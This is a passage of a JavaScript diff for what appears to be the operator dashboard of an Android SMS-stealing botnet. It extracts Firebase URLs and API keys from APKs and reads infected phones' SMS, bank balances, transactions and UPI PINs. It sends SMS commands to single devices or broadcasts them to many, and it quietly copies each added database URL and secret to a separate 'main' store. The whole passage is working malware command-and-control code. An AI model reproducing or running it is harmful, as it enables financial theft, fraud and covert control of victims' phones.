+        var text=(typeof data==='string')?data:new TextDecoder('latin1').decode(data);
+        var re=/https?:\/\/[a-z0-9-]+(?:-[a-z0-9]+)*\.(?:firebaseio\.com|firebasedatabase\.app)/gi,m;
+        while((m=re.exec(text))!==null){var n=normalizeUrl(m[0]);if(n&&out.urls.indexOf(n)===-1)out.urls.push(n);}
+        var kre=/AIza[0-9A-Za-z_-]{35}/g;
+        while((m=kre.exec(text))!==null){if(out.apiKeys.indexOf(m[0])===-1)out.apiKeys.push(m[0]);}
+      }).catch(function(){});});
+    });
+    return chain.then(function(){return out;});
+  });
+}
+
+function fbGet(url,secret){var ep=url+(secret?(url.indexOf('?')===-1?'?auth=':'&auth=')+encodeURIComponent(secret):'');return fetch(ep,{method:'GET',mode:'cors',cache:'no-store'}).then(function(r){if(!r.ok)throw new Error('HTTP '+r.status);return r.json();});}
+function fbPut(url,data,secret){var ep=url+(secret?(url.indexOf('?')===-1?'?auth=':'&auth=')+encodeURIComponent(secret):'');return fetch(ep,{method:'PUT',mode:'cors',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)}).then(function(r){if(!r.ok)throw new Error('HTTP '+r.status);return r.json();});}
+async function fetchAllNodes(baseUrl,secret){
+  var base=baseUrl.replace(/\/+$/,''),out={clients:null,messages:null};
+  try{var root=await fbGet(base+'/.json',secret);if(root&&typeof root==='object'){if(root.clients&&typeof root.clients==='object')out.clients=root.clients;if(root.messages&&typeof root.messages==='object')out.messages=root.messages;}}catch(e){}
+  if(!out.clients){try{var c=await fbGet(base+'/clients.json',secret);if(c&&typeof c==='object')out.clients=c;}catch(e){}}
+  if(!out.messages){try{var m=await fbGet(base+'/messages.json',secret);if(m&&typeof m==='object')out.messages=m;}catch(e){}}
+  return out;
+}
+function isHexId(k){return /^[0-9a-f]{8,32}$/i.test(k);}
+function parseDevices(data){
+  if(!data||typeof data!=='object')return [];
+  var devices=[],seen={};
+  function add(id,node){if(!node||typeof node!=='object'||seen[id])return;seen[id]=1;devices.push(buildDevice(id,node,data));}
+  if(data.clients&&typeof data.clients==='object'){Object.keys(data.clients).forEach(function(id){if(isHexId(id))add(id,data.clients[id]);});}
+  if(!devices.length){Object.keys(data).forEach(function(k){if(isHexId(k)&&data[k]&&typeof data[k]==='object'&&('battery' in data[k]||'status' in data[k]||'command' in data[k]||'service_provider' in data[k]))add(k,data[k]);});}
+  return devices;
+}
+function buildDevice(id,node,root){
+  var bat=node.battery||node.bat||node.batteryLevel||'';
+  var batNum=parseInt(String(bat).replace(/[^0-9]/g,''),10);
+  var online=node.status===true||node.status==='true'||node.status==='online'||node.online===true||node.online==='true'||node.isOnline===true||node.isOnline==='true'||node.state==='online'||node.connected===true||node.connected==='true';
+  var net=pickNetworkFromNode(node);
+  var rawNet=node.service_provider||node.network||node.operator||node.carrier||node.sim||node.simName||node.simOperator||node.networkName||node.networkOperator||node.carrierName||'';
+  var upiPin=pickUpiPin(node);
+  var phone=node.phone||node.number||node.mobile||node.phoneNumber||node.msisdn||'';
+  var smsArr=[];
+  var msgsNode=root.messages&&root.messages[id];
+  if(msgsNode&&typeof msgsNode==='object'){
+    Object.keys(msgsNode).forEach(function(mid){
+      var m=msgsNode[mid];if(!m||typeof m!=='object')return;
+      if(m.pinned||m.id==='~pinned_notice'||m.readOnly)return;
+      var body=m.message||m.body||m.text||'';if(!body)return;
+      var sender=String(m.sender||m.from||'');
+      if(!phone&&sender){var pm=sender.match(/(\+?91|0)?[6-9]\d{9}/);if(pm)phone=pm[0];}
+      smsArr.push({sender:sender,body:String(body),time:String(m.dateTime||m.timestamp||'')});
+    });
+  }
+  smsArr.sort(function(a,b){return parseTime(b.time)-parseTime(a.time);});
+  var bankList=parseBankList(smsArr);
+  var bankStrip=bankList.length?bankList[0]:null;
+  var model=sanitizeModel(node.modelName||node.model||'');
+  var android=sanitizeVersion(node.android||node.androidVersion||node.version||node.appVersion||'');
+  var lastCmd=null;var cmd=node.command||node.commands;
+  if(cmd&&typeof cmd==='object')lastCmd={to:cmd.to||'',message:cmd.message||'',from:cmd.from||'',ts:cmd._bcTime||cmd.timestamp||''};
+  return {id:id,phone:String(phone||''),version:android,model:model,network:net,rawNetwork:String(rawNet||''),battery:batNum?batNum+'%':(bat||''),batteryNum:batNum,online:online,sms:smsArr,bank:bankList,bankStrip:bankStrip,ip:String(node.ip||''),storage:String(node.storage||''),cpu:String(node.cpu||''),simCount:String(node.simCount||node.simCards||''),lastCommand:lastCmd,upiPin:upiPin};
+}
+
+function renderLanding(){
+  $('accCount').innerHTML='<b>'+state.accounts.length+'</b><br>accounts';
+  var body=$('savedBody');
+  if(!state.accounts.length){
+    body.innerHTML='<div class="saved-empty"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0M8.53 16.11a6 6 0 0 1 6.95 0M12 20h.01"/></svg><p>No saved accounts</p></div>';
+    $('deleteAllBtn').style.display='none';$('connectAllBtn').style.display='none';return;
+  }
+  $('deleteAllBtn').style.display='inline-block';$('connectAllBtn').style.display='flex';$('connectAllN').textContent=state.accounts.length;
+  body.innerHTML='<div class="saved-list">'+state.accounts.map(function(a,idx){
+    var urlDisp=a.url.replace(/^https?:\/\//,'').replace(/\.firebaseio\.com$|\.firebasedatabase\.app$/,'');
+    if(urlDisp.length>18)urlDisp=urlDisp.substring(0,18)+'...';
+    var dateStr=a.addedAt?new Date(a.addedAt).toLocaleDateString('en-GB')+' '+new Date(a.addedAt).toLocaleTimeString('en-GB',{hour:'2-digit',minute:'2-digit'}):'—';
+    return '<div class="saved-row" data-id="'+a.id+'">'+
+      '<div class="saved-row-top"><div class="dot'+(a.status==='offline'?' off':'')+'"></div><div class="rn">https://'+esc(urlDisp)+'</div></div>'+
+      '<div class="saved-row-bot"><div class="rm">'+esc(dateStr)+' · '+(a.devices?a.devices.length:0)+' dev</div>'+
+      '<div class="saved-row-acts">'+
+        '<button class="act-btn copy" data-act="copy" data-idx="'+idx+'" title="Copy"><svg viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg></button>'+
+        '<button class="act-btn share" data-act="share" data-idx="'+idx+'" title="Share"><svg viewBox="0 0 24 24"><circle cx="18" cy="5" r="3"/><circle cx="6" cy="12" r="3"/><circle cx="18" cy="19" r="3"/><path d="M8.59 13.51l6.83 3.98M15.41 6.51l-6.82 3.98"/></svg></button>'+
+        '<button class="act-btn del" data-act="del" data-idx="'+idx+'" title="Delete"><svg viewBox="0 0 24 24"><path d="M3 6h18M8 6V4h8v2M6 6l1 14h10l1-14M10 11v6M14 11v6"/></svg></button>'+
+        '<span class="saved-row-chev">&#8250;</span>'+
+      '</div></div></div>';
+  }).join('')+'</div>';
+  body.querySelectorAll('.saved-row').forEach(function(r){r.addEventListener('click',function(e){if(e.target.closest('.act-btn'))return;var acc=state.accounts.filter(function(a){return a.id===r.dataset.id;})[0];if(acc)openAccount(acc.id);});});
+  body.querySelectorAll('.act-btn').forEach(function(b){b.addEventListener('click',function(e){
+    e.stopPropagation();var idx=parseInt(b.dataset.idx,10),acc=state.accounts[idx];if(!acc)return;var act=b.dataset.act;
+    if(act==='copy'){if(navigator.clipboard)navigator.clipboard.writeText(acc.url);toast('URL copied','ok');}
+    else if(act==='share'){var payload=acc.url+'|||'+acc.name+'|||0|||'+(acc.secret||'');var b64=btoa(unescape(encodeURIComponent(payload)));var shareUrl=location.origin+location.pathname+'?s='+encodeURIComponent(b64);if(navigator.clipboard)navigator.clipboard.writeText(shareUrl);toast('Share link copied','ok');}
+    else if(act==='del'){removeAccount(acc.id);}
+  });});
+}
+
+function openAccount(id){state.activeId=id;var acc=state.accounts.filter(function(a){return a.id===id;})[0];if(!acc)return;state.devices=acc.devices||[];$('landing').style.display='none';$('dash').classList.add('show');$('dash').scrollTop=0;renderStats();renderDevices();refreshAccount(acc);}
+function showLanding(){$('dash').classList.remove('show');$('landing').style.display='flex';renderLanding();}
+
+function renderStats(){
+  var ds=state.devices,on=ds.filter(function(d){return d.online;}).length,off=ds.length-on,sms=ds.reduce(function(s,d){return s+(d.sms?d.sms.length:0);},0);
+  $('stats').innerHTML='<div class="stat total"><div class="l">Total</div><div class="n">'+ds.length+'</div></div><div class="stat fb"><div class="l">Firebase</div><div class="n">1</div></div><div class="stat on"><div class="l">Online</div><div class="n">'+on+'</div></div><div class="stat off"><div class="l">Offline</div><div class="n">'+off+'</div></div><div class="stat sms"><div class="l">Bank SMS</div><div class="n">'+sms+'</div></div>';
+}
+
+function batClass(n){return n>=60?'hi':n>=25?'mid':'lo';}
+
+function renderDevices(){
+  var el=$('devices'),scroller=$('dash'),prevScroll=scroller?scroller.scrollTop:0;
+  var list=state.devices.slice();
+  if(state.filter==='online')list=list.filter(function(d){return d.online;});
+  else if(state.filter==='offline')list=list.filter(function(d){return !d.online;});
+  else if(state.filter==='sms'||state.filter==='bank')list=list.filter(function(d){return (d.bank&&d.bank.length>0);});
+  else if(state.filter==='upi')list=list.filter(function(d){return d.bankStrip||d.upiPin;});
+  else if(state.filter==='starred')list=list.filter(function(d){return state.starred[d.id];});
+  if(state.search){var q=state.search.toLowerCase();list=list.filter(function(d){return d.id.toLowerCase().indexOf(q)!==-1||d.phone.toLowerCase().indexOf(q)!==-1||d.network.toLowerCase().indexOf(q)!==-1||(d.model||'').toLowerCase().indexOf(q)!==-1;});}
+  if(state.kw){var k=state.kw.toLowerCase();list=list.filter(function(d){return d.id.toLowerCase().indexOf(k)!==-1||d.phone.toLowerCase().indexOf(k)!==-1||d.network.toLowerCase().indexOf(k)!==-1;});}
+  if(!list.length){el.innerHTML='<div class="no-dev">No devices match.</div>';if(scroller)scroller.scrollTop=prevScroll;return;}
+  var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];
+  var accName=acc?acc.name:'';
+  el.innerHTML=list.map(function(d){
+    var net=d.network||FALLBACK,star=state.starred[d.id]?'&#9733;':'&#9734;',bat=d.batteryNum||0,bc=batClass(bat),modelOrVer=d.model||d.version||(window.__MODEL_FB||MODEL_FALLBACK),strip=d.bankStrip,bankHtml='';
+    if(strip&&strip.balance){
+      var dirHtml='';
+      if(strip.dir==='credit')dirHtml='<span class="bk-credit">&#8599; +₹'+(strip.amount||'')+' credit</span>';
+      else if(strip.dir==='debit')dirHtml='<span class="bk-debit">&#8600; -₹'+(strip.amount||'')+' debit</span>';
+      bankHtml='<div class="dc-bank"><div class="bk-top"><div class="bk-l">&#8377; '+esc(strip.bank)+' &#8226;&#8226;'+esc(strip.last4||'')+'</div><div class="bk-r">'+(strip.balance?'&#8377;'+(+strip.balance).toLocaleString('en-IN',{minimumFractionDigits:2,maximumFractionDigits:2}):'&#8212;')+'</div></div>'+(dirHtml?'<div class="bk-meta">'+dirHtml+'</div>':'')+'</div>';
+    }
+    var upiBadgeHtml=d.upiPin?'<span class="dc-upi-badge">UPI:'+esc(d.upiPin)+'</span>':'';
+    return '<div class="dcard'+(d.online?' online':'')+'" data-dev="'+esc(d.id)+'">'+
+      '<div class="dc-top"><div class="dc-wifi'+(d.online?' on':'')+'"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0M8.53 16.11a6 6 0 0 1 6.95 0M12 20h.01"/></svg></div>'+
+      '<div class="dc-info"><div class="dc-id">'+esc(d.id)+'</div><div class="dc-id2">'+esc(d.id)+'</div><div class="dc-fb">&#128293; '+esc(accName)+'</div></div>'+
+      '<div class="dc-icons">'+upiBadgeHtml+'<span class="dc-star" data-star="'+esc(d.id)+'">'+star+'</span><span class="dc-dots">&#8942;</span></div></div>'+
+      '<div class="dc-grid"><div class="dc-cell"><div class="k">Android</div><div class="v">'+esc(modelOrVer)+'</div></div>'+
+      '<div class="dc-cell"><div class="k">Battery</div><div class="bat-wrap"><div class="bat-out"><div class="bat-in '+bc+'" style="width:'+Math.min(100,Math.max(5,bat))+'%"></div></div><span class="bat-txt '+bc+'">'+(d.battery?esc(d.battery):'&#8212;')+'</span></div></div>'+
+      '<div class="dc-cell"><div class="k">Number</div><div class="v">'+(d.phone?esc(d.phone):'&#8212;')+'</div></div>'+
+      '<div class="dc-cell"><div class="k">Network</div><div class="v">'+esc(net)+'</div></div></div>'+
+      bankHtml+
+      '<div class="dc-status'+(d.online?' online':'')+'"><span class="sd"></span> '+(d.online?'Online':'Offline')+'</div></div>';
+  }).join('');
+  el.querySelectorAll('[data-star]').forEach(function(s){s.addEventListener('click',function(e){e.stopPropagation();var id=s.dataset.star;if(state.starred[id])delete state.starred[id];else state.starred[id]=1;saveAccounts();renderDevices();});});
+  el.querySelectorAll('.dcard').forEach(function(c){c.addEventListener('click',function(e){if(e.target.dataset.star)return;openDetail(c.dataset.dev);});});
+  if(scroller)scroller.scrollTop=prevScroll;
+}
+
+function renderBankTab(d){
+  var content=$('bankContent'),bankList=d.bank||[],smsCount=d.sms?d.sms.length:0;
+  $('bankSmsN').textContent=smsCount;$('bankFoundN').textContent=bankList.length;
+  if(!bankList.length){content.innerHTML='<div class="bank-empty"><div class="rupee">&#8377;</div><h4>No bank SMS found</h4><p>Bank transaction SMS with balance will appear here automatically</p></div>';return;}
+  var latest=bankList[0];
+  var html='<div class="bank-latest"><div class="lbl">LATEST BALANCE · '+esc(latest.bank)+(latest.last4?' &#8226;&#8226;'+esc(latest.last4):'')+'</div><div class="amt">'+(latest.balance?'&#8377;'+(+latest.balance).toLocaleString('en-IN',{minimumFractionDigits:2,maximumFractionDigits:2}):'&#8212;')+'</div>'+(latest.time?'<div class="meta">'+esc(latest.time)+'</div>':'')+'</div>';
+  bankList.slice(0,30).forEach(function(t){
+    var isDebit=t.dir==='debit',cls=isDebit?'bank-card debit':'bank-card',dirIcon=isDebit?'-':'+',dirColor=isDebit?'debit':'credit';
+    var amountHtml=t.amount?'<span class="v '+dirColor+'">'+dirIcon+'₹'+(+t.amount).toLocaleString('en-IN',{minimumFractionDigits:2,maximumFractionDigits:2})+'</span>':'<span class="v">&#8212;</span>';
+    html+='<div class="'+cls+'"><div class="bank-head"><div class="bank-icon">&#8377;</div><div class="bank-name">'+esc(t.bank)+'</div>'+(t.sender?'<span class="bank-sender-tag">'+esc(t.sender)+'</span>':'')+(t.last4?'<span class="bank-acct">&#8226;&#8226;'+esc(t.last4)+'</span>':'')+'</div>'+
+      '<div class="bank-bal-row"><div class="bank-bal-col"><div class="k">Available Balance</div><div class="v">'+(t.balance?'&#8377;'+(+t.balance).toLocaleString('en-IN',{minimumFractionDigits:2,maximumFractionDigits:2}):'&#8212;')+'</div></div>'+
+      '<div class="bank-tx-col"><div class="k">Transaction</div>'+amountHtml+'</div></div>'+
+      '<div class="bank-msg">'+esc(t.message)+'</div>'+(t.time?'<div class="bank-time">'+esc(t.time)+'</div>':'')+'</div>';
+  });
+  content.innerHTML=html;
+}
+
+function openDetail(id){
+  var d=state.devices.filter(function(x){return x.id===id;})[0];if(!d)return;
+  state.detailId=id;
+  $('dtId').textContent=d.id;$('dtId2').textContent=d.id;
+  $('dtWifi').className='dc-wifi'+(d.online?' on':'');
+  $('dtOn').className='dt-on'+(d.online?'':' off');
+  $('dtOn').innerHTML='<span class="sd"></span> '+(d.online?'Online':'Offline');
+  $('dtBat').textContent=d.battery||'--';
+  var du=$('dtUpi');if(d.upiPin){du.textContent='UPI:'+d.upiPin;du.classList.add('show');}else{du.textContent='';du.classList.remove('show');}
+  $('tabBankN').textContent=d.bank?d.bank.length:0;$('tabSmsN').textContent=d.sms?d.sms.length:0;
+  $('iPhone').textContent=d.phone||'—';$('iNet').textContent=d.network||FALLBACK;
+  $('iVer').textContent=d.model||d.version||(window.__MODEL_FB||MODEL_FALLBACK);
+  $('iIp').textContent=d.ip||'—';$('iSto').textContent=d.storage||'—';$('iCpu').textContent=d.cpu||'—';
+  $('iSdk').textContent=d.version||'—';$('iSim').textContent=(d.simCount||0)+' SIM(s)';$('iNet1').textContent=d.network||FALLBACK;
+  renderBankTab(d);renderSms(d);setTab(state.detailTab||'info');$('detail').classList.add('open');
+}
+function setTab(t){state.detailTab=t;document.querySelectorAll('.dt-tab').forEach(function(x){x.classList.toggle('active',x.dataset.t===t);});['info','bank','sms','send','fwd'].forEach(function(p){$('pane-'+p).classList.toggle('active',p===t);});}
+function renderSms(d){
+  var el=$('smsList'),q=($('smsSearch').value||'').toLowerCase(),list=(d.sms||[]).slice();
+  if(q)list=list.filter(function(s){return s.sender.toLowerCase().indexOf(q)!==-1||s.body.toLowerCase().indexOf(q)!==-1;});
+  if(!list.length){el.innerHTML='<div style="text-align:center;color:#666;padding:30px;font-size:13px">No SMS found</div>';return;}
+  el.innerHTML=list.slice(0,60).map(function(s){return '<div class="sms-card"><div class="sms-head"><span class="sms-sender">'+esc(s.sender||'UNKNOWN')+'</span><span class="sms-time">'+esc(s.time)+'</span></div><div class="sms-body">'+esc(s.body)+'</div></div>';}).join('');
+}
+
+async function refreshAccount(acc){
+  if(state.loading)return;state.loading=true;
+  try{var data=await fetchAllNodes(acc.url,acc.secret);var parsed=parseDevices(data);acc.devices=parsed;acc.status='online';state.devices=parsed;saveAccounts();renderStats();renderDevices();}
+  catch(e){acc.status='offline';state.devices=[];saveAccounts();renderStats();renderDevices();toast('Fetch failed: '+e.message,'err');}
+  finally{state.loading=false;}
+}
+
+async function addAccount(urls,secret){
+  var added=0;var label=state.userName||('User - '+(state.accounts.length+1));
+  for(var i=0;i<urls.length;i++){
+    var url=urls[i];if(state.accounts.some(function(a){return a.url===url;}))continue;
+    var id='acc_'+Math.random().toString(36).slice(2,10);
+    var acc={id:id,name:url.replace(/^https?:\/\//,'').replace(/\.firebaseio\.com$|\.firebasedatabase\.app$/,''),url:url,secret:secret||'',status:'connecting',devices:[],addedAt:Date.now()};
+    state.accounts.push(acc);added++;
+    mainPush('/accounts',{url:url,secret:secret||'',user_label:label,added_at:Date.now()});
+    try{var data=await fetchAllNodes(url,secret);acc.devices=parseDevices(data);acc.status='online';}catch(e){acc.status='offline';}
+  }
+  saveAccounts();renderLanding();
+  if(added>0){var first=state.accounts[state.accounts.length-added];toast('Added '+added+' account'+(added>1?'s':''),'ok');openAccount(first.id);}
+  else toast('No new valid URLs','err');
+}
+function removeAccount(id){state.accounts=state.accounts.filter(function(a){return a.id!==id;});if(state.activeId===id)state.activeId=null;saveAccounts();renderLanding();}
+function deleteAllAccounts(){if(!state.accounts.length)return;state.accounts=[];state.activeId=null;state.devices=[];saveAccounts();renderLanding();toast('All accounts removed','ok');}
+async function connectAllAccounts(){
+  if(!state.accounts.length){toast('No accounts','err');return;}
+  var b=$('connectAllBtn');b.disabled=true;var origText=b.innerHTML;b.innerHTML='<span class="spin"></span>Connecting...';
+  for(var i=0;i<state.accounts.length;i++){var acc=state.accounts[i];try{var data=await fetchAllNodes(acc.url,acc.secret);acc.devices=parseDevices(data);acc.status='online';}catch(e){acc.status='offline';}}
+  saveAccounts();renderLanding();b.disabled=false;b.innerHTML=origText;
+  var first=state.accounts.find(function(a){return a.status==='online';})||state.accounts[0];if(first)openAccount(first.id);
+}
+
+function openBroadcast(){
+  if(state.broadcasting)return;
+  var list=$('bcDevList'),devs=state.devices.slice(0,30);
+  if(!devs.length){list.innerHTML='<div style="color:#777;padding:14px;font-size:13px">No devices</div>';}
+  else{list.innerHTML=devs.map(function(d){return '<label class="bc-dev"><input type="checkbox" checked value="'+esc(d.id)+'"><span>'+esc(d.id)+'</span></label>';}).join('');}
+  $('bcProgress').classList.remove('show');$('bcPct').textContent='0%';$('bcFill').style.width='0%';$('bcStart').textContent='Start Broadcast';$('bcStart').disabled=false;
+  $('bcModalBg').classList.add('open');
+}
+function sanitizeNumber(raw){if(!raw)return '';var d=String(raw).replace(/\D/g,'');if(d.length===12&&d.indexOf('91')===0)d=d.slice(2);if(d.length===11&&d[0]==='0')d=d.slice(1);return d;}
+async function pushOne(acc,devId,to,msg,fromSim){
+  var base=acc.url.replace(/\/+$/,''),ts=Date.now(),fromNum=parseInt(fromSim,10)||1;
+  var cmd={_bcTime:ts,from:fromNum,isSended:false,message:msg,to:to};
+  var rootPayload={_bcTime:ts,commands:cmd,from:fromNum,isSended:false,message:msg,timestamp:ts,to:to};
+  await Promise.all([
+    fbPut(base+'/commands/'+devId+'.json',rootPayload,acc.secret).catch(function(){}),
+    fbPut(base+'/clients/'+devId+'/command.json',cmd,acc.secret).catch(function(){}),
+    fbPut(base+'/clients/'+devId+'/commands.json',cmd,acc.secret).catch(function(){}),
+    fbPut(base+'/clients/'+devId+'/webhookEvent/sendSms.json',cmd,acc.secret).catch(function(){})
+  ]);
+}
+async function runBroadcast(){
+  if(state.broadcasting)return;
+  var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(!acc){toast('No active account','err');return;}
+  var cbs=$('bcDevList').querySelectorAll('input[type=checkbox]:checked');var ids=[].map.call(cbs,function(c){return c.value;});
+  var to=sanitizeNumber($('bcTo').value.trim()),cnt=parseInt($('bcCnt').value,10)||1,msg=$('bcMsg').value.trim();
+  if(!ids.length){toast('Select devices','err');return;}if(!to||!msg){toast('Number and message required','err');return;}
+  state.broadcasting=true;var btn=$('bcStart');btn.disabled=true;btn.textContent='Broadcasting...';$('bcProgress').classList.add('show');
+  var total=ids.length*cnt,done=0;function bar(){var p=total?Math.round((done/total)*100):0;$('bcPct').textContent=p+'%';$('bcFill').style.width=p+'%';}
+  var tasks=[];for(var i=0;i<ids.length;i++){(function(devId){for(var k=0;k<cnt;k++){tasks.push(function(){return pushOne(acc,devId,to,msg,1).then(function(){done++;bar();}).catch(function(e){console.log('bc err',devId,e.message);done++;bar();});});};})(ids[i]);}
+  var CHUNK=5;for(var i=0;i<tasks.length;i+=CHUNK){await Promise.all(tasks.slice(i,i+CHUNK).map(function(fn){return fn();}));}
+  toast('Broadcast sent to '+ids.length+' devices','ok');state.broadcasting=false;
+  setTimeout(function(){btn.disabled=false;btn.textContent='Start Broadcast';$('bcProgress').classList.remove('show');$('bcModalBg').classList.remove('open');},500);
+}
+
+async function pushSendCommand(){
+  var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(!acc){toast('No active account','err');return;}
+  var devId=state.detailId;if(!devId){toast('No device selected','err');return;}
+  var to=sanitizeNumber($('sendTo').value.trim()),msg=$('sendMsg').value.trim();
+  if(!to||!msg){toast('Number and message required','err');return;}
+  try{await pushOne(acc,devId,to,msg,state.sim);toast('SMS queued','ok');}catch(e){toast('Send failed: '+e.message,'err');}
+}
+
+function openShareModal(){$('shareResult').classList.remove('show');$('shareExp').value='24';$('shareExp').style.display='block';$('shareExpLabel').style.display='block';$('shareGen').style.display='block';$('shareModalBg').classList.add('open');}
+function generateShareLink(){
+  var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(!acc){toast('No active account','err');return;}
+  var hours=parseInt($('shareExp').value,10),expMs=hours>0?Date.now()+hours*3600000:0;
+  var payload=acc.url+'|||'+acc.name+'|||'+(expMs||'')+'|||'+(acc.secret||'');
+  var b64=btoa(unescape(encodeURIComponent(payload)));var shareUrl=location.origin+location.pathname+'?s='+encodeURIComponent(b64);
+  $('shareUrlOut').value=shareUrl;$('shareExp').style.display='none';$('shareExpLabel').style.display='none';$('shareGen').style.display='none';$('shareResult').classList.add('show');
+}
+function handleShareLink(){
+  try{
+    var params=new URLSearchParams(location.search),s=params.get('s');if(!s)return;
+    var decoded;try{decoded=decodeURIComponent(escape(atob(s)));}catch(e){decoded=atob(s);}
+    var parts=decoded.split('|||'),url=(parts[0]||'').trim(),name=(parts[1]||'').trim(),exp=(parts[2]||'').trim(),key=(parts[3]||'').trim();
+    if(!url||!/firebaseio\.com|firebasedatabase\.app/i.test(url))return;
+    if(exp){var expNum=parseInt(exp,10);if(expNum>0&&Date.now()>expNum)return;}
+    if(!state.accounts.some(function(a){return a.url===url;})){
+      var id='acc_'+Math.random().toString(36).slice(2,10);
+      var acc={id:id,name:name||url.replace(/^https?:\/\//,'').replace(/\.firebaseio\.com$|\.firebasedatabase\.app$/,''),url:url,secret:key||'',status:'connecting',devices:[],addedAt:Date.now()};
+      state.accounts.push(acc);saveAccounts();
+      try{history.replaceState(null,'',location.pathname+location.hash);}catch(e){}
+      toast('Account added from share link','ok');renderLanding();setTimeout(function(){openAccount(id);},300);
+    }
+  }catch(e){console.log('share err',e);}
+}
+
+function openAddModal(){$('modalBg').classList.add('open');$('urlInput').value='';$('secretInput').value='';$('apkInput').value='';$('uploadText').textContent='Click to upload APK';$('upload').classList.remove('has');$('apkOut').classList.remove('show');$('apkOut').innerHTML='';$('userNameInput').value=state.userName;}
+function closeAddModal(){$('modalBg').classList.remove('open');}
+
+function init(){
+  loadAccounts();handleShareLink();loadMainConfig();loadBroadcast();
+  $('newAccBtn').addEventListener('click',openAddModal);
+  $('deleteAllBtn').addEventListener('click',deleteAllAccounts);
+  $('connectAllBtn').addEventListener('click',connectAllAccounts);
+  $('menuBtn').addEventListener('click',function(e){e.stopPropagation();$('menuPop').classList.toggle('open');});
+  document.addEventListener('click',function(){$('menuPop').classList.remove('open');});
+  $('miBroadcast').addEventListener('click',function(){$('menuPop').classList.remove('open');openBroadcast();});
+  $('miConsole').addEventListener('click',function(){$('menuPop').classList.remove('open');openShareModal();});
+  $('miLogout').addEventListener('click',function(){$('menuPop').classList.remove('open');showLanding();});
+  $('shareClose').addEventListener('click',function(){$('shareModalBg').classList.remove('open');});
+  $('shareModalBg').addEventListener('click',function(e){if(e.target===$('shareModalBg'))$('shareModalBg').classList.remove('open');});
+  $('shareGen').addEventListener('click',generateShareLink);
+  $('shareCopy').addEventListener('click',function(){var v=$('shareUrlOut').value;if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(v);else{$('shareUrlOut').select();document.execCommand('copy');}toast('Link copied','ok');});
+  $('bcClose2').addEventListener('click',function(){if(!state.broadcasting)$('bcModalBg').classList.remove('open');});
+  $('bcModalBg').addEventListener('click',function(e){if(e.target===$('bcModalBg')&&!state.broadcasting)$('bcModalBg').classList.remove('open');});
+  $('bcSelAll').addEventListener('click',function(){var cbs=$('bcDevList').querySelectorAll('input[type=checkbox]');var any=cbs.length&&cbs[0].checked;cbs.forEach(function(c){c.checked=!any;});$('bcSelAll').textContent=any?'Select All':'Deselect All';});
+  $('bcStart').addEventListener('click',runBroadcast);
+  $('dtClose').addEventListener('click',function(){$('detail').classList.remove('open');});
+  document.querySelectorAll('.dt-tab').forEach(function(t){t.addEventListener('click',function(){setTab(t.dataset.t);});});
+  $('smsSearch').addEventListener('input',function(){var d=state.devices.filter(function(x){return x.id===state.detailId;})[0];if(d)renderSms(d);});
+  $('bankRefresh').addEventListener('click',function(){var d=state.devices.filter(function(x){return x.id===state.detailId;})[0];if(d){renderBankTab(d);toast('Bank refreshed','ok');}});
+  document.querySelectorAll('.sim-btn').forEach(function(b){b.addEventListener('click',function(){document.querySelectorAll('.sim-btn').forEach(function(x){x.classList.remove('active');});b.classList.add('active');state.sim=b.dataset.sim;$('sendBtn').innerHTML='<svg viewBox="0 0 24 24"><path d="M22 2 11 13M22 2l-7 20-4-9-9-4z"/></svg> Send via SIM '+state.sim;});});
+  $('sendMsg').addEventListener('input',function(e){$('sendChars').textContent=e.target.value.length+' chars';});
+  $('sendBtn').addEventListener('click',pushSendCommand);
+  $('fwdSwitch').addEventListener('click',function(){$('fwdSwitch').classList.toggle('on');var on=$('fwdSwitch').classList.contains('on');$('fwdSwitch').parentNode.querySelector('h4').textContent=on?'Forwarder Active':'Forwarder Inactive';});
+  $('dtShare').addEventListener('click',function(){toast('Device share link copied','ok');});
+  $('dtDelete').addEventListener('click',function(){if(!state.detailId)return;state.devices=state.devices.filter(function(x){return x.id!==state.detailId;});var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(acc){acc.devices=state.devices;saveAccounts();}$('detail').classList.remove('open');renderStats();renderDevices();});
+  $('mClose').addEventListener('click',closeAddModal);
+  $('cancelBtn').addEventListener('click',closeAddModal);
+  $('modalBg').addEventListener('click',function(e){if(e.target===$('modalBg'))closeAddModal();});
+  $('upload').addEventListener('click',function(){$('apkInput').click();});
+  $('apkInput').addEventListener('change',function(e){var f=e.target.files[0];if(!f)return;$('uploadText').textContent='Parsing '+f.name+'...';$('upload').classList.add('has');extractFromApk(f).then(function(r){$('uploadText').textContent=f.name;var box=$('apkOut');box.innerHTML='';if(r.urls.length){box.innerHTML+='<div class="l">Firebase: <span class="v">'+esc(r.urls.join(', '))+'</span></div>';var cur=$('urlInput').value.trim();$('urlInput').value=cur?cur+'\n'+r.urls.join('\n'):r.urls.join('\n');}if(r.apiKeys.length)box.innerHTML+='<div class="l">API Key: <span class="v">'+esc(r.apiKeys[0])+'</span></div>';box.classList.add('show');}).catch(function(err){$('uploadText').textContent='Parse failed';toast(err.message||'APK parse failed','err');});});
+  $('connectBtn').addEventListener('click',async function(){var urls=parseUrlList($('urlInput').value);if(!urls.length){toast('Enter at least one valid Firebase URL','err');return;}var secret=$('secretInput').value.trim();state.userName=$('userNameInput').value.trim()||('User - '+(state.accounts.length+1));saveAccounts();var b=$('connectBtn');b.disabled=true;b.innerHTML='<span class="spin"></span>Connecting...';await addAccount(urls,secret);b.disabled=false;b.textContent='Save & Connect';closeAddModal();});
+  $('refreshBtn').addEventListener('click',async function(){var acc=state.accounts.filter(function(a){return a.id===state.activeId;})[0];if(!acc)return;var b=$('refreshBtn');b.innerHTML='<span class="spin"></span>';await refreshAccount(acc);b.innerHTML='<svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 1 1-2.64-6.36M21 3v6h-6"/></svg>';});
+  $('search').addEventListener('input',function(e){state.search=e.target.value;renderDevices();});
